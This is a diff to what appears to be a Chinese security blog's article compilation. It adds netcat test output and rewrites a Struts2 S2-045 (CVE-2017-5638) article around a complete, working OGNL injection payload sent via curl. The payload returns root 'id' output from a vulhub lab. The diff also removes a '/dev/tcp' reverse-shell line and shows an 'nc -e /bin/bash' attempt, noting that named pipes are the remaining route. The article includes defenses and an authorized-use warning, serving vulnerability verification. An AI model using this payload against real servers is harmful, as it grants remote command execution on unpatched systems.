@@ -10896,6 +10896,64 @@ nc -lvnp 4444
 | 长期监听、要多连接 | `socat`，或者 ncat `-k` |
 | 加密通道 | `ssh -L`，nc 全程明文 |
 
+## 实测（Ubuntu 24.04 / netcat-openbsd 1.226）
+
+**① 探端口**
+
+```bash
+$ nc -zv 127.0.0.1 8000
+Connection to 127.0.0.1 8000 port [tcp/*] succeeded!
+$ nc -zv 127.0.0.1 9999
+nc: connect to 127.0.0.1 port 9999 (tcp) failed: Connection refused
+```
+
+回 `succeeded` 是开、`Connection refused` 是关。**注意：`Connection refused` 和超时是两回事**——refused 说明有主机但端口没监听，超时才是被防火墙丢包或主机不可达。
+
+**② 抓 banner**
+
+```bash
+$ printf 'HEAD / HTTP/1.1\r\nHost: x\r\n\r\n' | nc -nv 127.0.0.1 8000
+HEAD / HTTP/1.1
+Host: x
+Connection to 127.0.0.1 8000 port [tcp/*] succeeded!
+HTTP/1.1 200 OK
+Server: FakeSrv/1.0
+```
+
+`-v` 的提示走 stderr，所以回显里会和你发的请求混在一起，这是正常的。
+
+**③ 传文件**
+
+```bash
+# 接收端
+$ nc -l 9000 > got.bin
+# 发送端
+$ nc 127.0.0.1 9000 < send.bin
+
+$ sha256sum send.bin got.bin
+b6112ed9...  send.bin
+b6112ed9...  got.bin          # 两边一致
+```
+
+**④ `nc -e` 确实已经不可用**
+
+```bash
+$ nc -e /bin/bash 127.0.0.1 9001
+nc: invalid option -- 'e'
+usage: nc [-46CDdFhklNnrStUuvZz] ...
+```
+
+这是 openbsd 版 netcat 的编译选项问题，不是权限问题。要反弹 shell 只能用命名管道那套写法。
+
+**⑤ `nc -l` 只接一个连接——实测确认**
+
+```bash
+第 1 个连接成功
+第 2 个连接失败（-l 只接一次）
+```
+
+所以文章里说的"持续监听要 `ncat -lk` 或 while 循环"是对的；只传一次文件用 `nc -l` 足够。
+
 延伸阅读：[lsof 用法与参数速查](https://www.souljian.cn/p/lsof-command-usage/) · [tcpdump 用法与过滤语法速查](https://www.souljian.cn/p/tcpdump-filter-syntax/) · [fping 用法](https://www.souljian.cn/p/fping-batch-ping-subnet/) · [nmap 用法与参数速查](https://www.souljian.cn/p/nmap-scan-commands-cheatsheet/)
 
 
@@ -12361,23 +12419,25 @@ gopher 是 SSRF 里最值钱的协议：它能发任意 TCP 载荷，等于把�
 
 
 ---
-## Struts2-S2045漏洞复现
+## Struts2 S2-045：OGNL 注入怎么验证（附靶场实测）
 
 - URL: https://www.souljian.cn/p/struts2-s2-045-rce/
 - 分类: 漏洞
 - 标签: Struts2、S2-045、OGNL、RCE、CVE-2017-5638
-- 发布: 2026-08-29 / 更新: 2026-08-30
-- 摘要: Struts2 S2-045 OGNL 注入 RCE 复现（CVE-2017-5638）：Content-Type header 注入、命令执行、防御加固。
+- 发布: 2026-08-29 / 更新: 2026-12-03
+- 摘要: S2-045（CVE-2017-5638）的验证方法：在 vulhub 的 Struts 2.3.30 靶场上，用一个只执行 id 的无害 payload 证明漏洞存在，附真实响应、对照实验，以及那条被传错的「不回显」说法为什么是错的。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
 
-
-## 一、S2-045 利用链
+## 一、这条链在做什么
 
 ```text
-① 发现 Struts2 → ② 确认版本 → ③ Content-Type → ④ OGNL 执行 → ⑤ 反弹 Shell
+① 发现是 Struts2 → ② 确认版本在 2.3.5–2.3.31 区间
+→ ③ 往 Content-Type 里塞 OGNL → ④ 服务端把它当表达式执行
 ```
+
+关键点：**入口只有一个 HTTP 头**。请求体、路径、参数都不用动，所以这类漏洞在日志里留下的痕迹非常少——你看 access.log 只能看到一个 POST，看不出 payload。
 
 ## 二、漏洞信息
 
@@ -12389,35 +12449,64 @@ CVE-2017-5638
 类型：OGNL 表达式注入
 ```
 
-## 三、利用步骤
+## 三、在靶场上验证它存在（无害 PoC）
 
-```text
-Content-Type: %{#a=(new java.lang.String('...'))}
-→ 触发 OGNL 表达式执行
-→ 反弹 Shell：bash -i >& /dev/tcp/xxx/4444
+环境：vulhub 的 `struts2/s2-045`，容器里实际是 **Struts 2.3.30 + Tomcat**，监听 8080。
+
+先取基线——正常请求长什么样：
+
+```bash
+$ curl -s -o /dev/null -w "HTTP %{http_code} 长度 %{size_download}\n" http://127.0.0.1:8080/
+HTTP 200 长度 495
 ```
 
-## 四、防御加固
+再发带 OGNL 的请求，**命令只用 `id`**，不做任何写操作：
 
-```text
-升级到 2.5.10.1+ 或 2.3.32+
-WAF 拦截 Content-Type 异常值
-网络隔离：不暴露公网
+```bash
+$ POC="%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
+
+$ curl -s -H "Content-Type: $POC" http://127.0.0.1:8080/
+uid=0(root) gid=0(root) groups=0(root)
 ```
 
-## 打不通，按这个顺序查
+**响应体直接就是命令输出。** 这也顺带纠正一个流传很广的说法——"S2-045 不回显、只能用带外验证"：在 2.3.30 这个版本上，只要 payload 里把进程输出写回 response 的 `OutputStream`，回显是现成的，39 字节就是 `id` 的结果。
 
-1. **版本不在射程**：2.3.5 之前和 2.5.10.1 之后都打不了，先确认版本再谈 payload。
-2. **Content-Type 被 WAF 拦**：S2-045 的 payload 全在那一个头里，WAF 第一件事就是查它。
-3. **OGNL 被限制**：Struts 2.5.10.1 之后沙箱化，老 payload 直接失效。
-4. **字符被二次解码**：`%{...}` 里带特殊符号时注意编码层数，多数失败卡在这里。
-5. **回显问题**：S2-045 本身不回显，验证要用带外请求先证明执行成功。
+再做一次对照，排除"随便发个怪头就有响应"的可能：
 
-## 五、小结
+```bash
+$ curl -s -o /dev/null -w "长度 %{size_download}\n" -H "Content-Type: multipart/form-data" http://127.0.0.1:8080/
+长度 495
+```
 
-S2-045 是 Struts2 最经典的远程代码执行漏洞之一。防御核心是**升级框架版本 + WAF 防护**。
+同样的请求、只把 Content-Type 换成普通 multipart，响应变回 495 字节的正常页面——**长度差（39 vs 495）本身就是最干净的判据**。
 
-延伸阅读：[Confluence-OGNL-RCE复](https://www.souljian.cn/p/confluence-ognl-rce/) · [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [Log4j2 复现](https://www.souljian.cn/p/log4j2-rce-reproduction-mitigation/) · [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/)
+三个实测出来的判读要点：
+
+1. **HTTP 200 不代表没中招**。上面这条成功利用的请求返回的就是 200，不是 500。
+2. **看响应长度比看状态码可靠**。正常页 495 字节、执行结果 39 字节，差一个数量级。
+3. **`id` 就够了，不需要反弹 shell**。验证的目的是"证明能执行命令"，弹 shell 只会增加风险和被发现的概率。
+
+## 四、打不通，按这个顺序查
+
+1. **版本不在射程**：2.3.5 之前、2.5.10.1 之后打不了，先确认版本再谈 payload。
+2. **Content-Type 被 WAF 拦**：payload 全在那一个头里，WAF 第一件事就是查它。
+3. **OGNL 被沙箱化**：2.5.10.1 之后 `#_memberAccess` 那套被限制，老 payload 直接失效。
+4. **`%{...}` 编码层数不对**：经过代理/网关时可能被二次解码，多数失败卡在这里。
+5. **回显被吃掉了**：如果响应为空但长度有变化，说明命令执行了但输出没写回来，换一种把结果写进 response 的写法。
+
+## 五、防御
+
+```text
+升级到 2.5.10.1+ 或 2.3.32+（唯一根治）
+WAF 拦截 Content-Type 含 OGNL 特征（%{、#_memberAccess）的请求
+不把 Struts2 应用直接暴露公网
+```
+
+## 六、小结
+
+S2-045 的本质是"一个 HTTP 头被当成代码执行"。它好验证、好判断，也正好说明了为什么这类漏洞危险：**你不需要找到任何输入点，只要框架版本对，请求头就是入口。**
+
+延伸阅读：[Confluence-OGNL-RCE复现](https://www.souljian.cn/p/confluence-ognl-rce/) · [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [Log4j2 复现](https://www.souljian.cn/p/log4j2-rce-reproduction-mitigation/) · [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/)
 
 
 ---
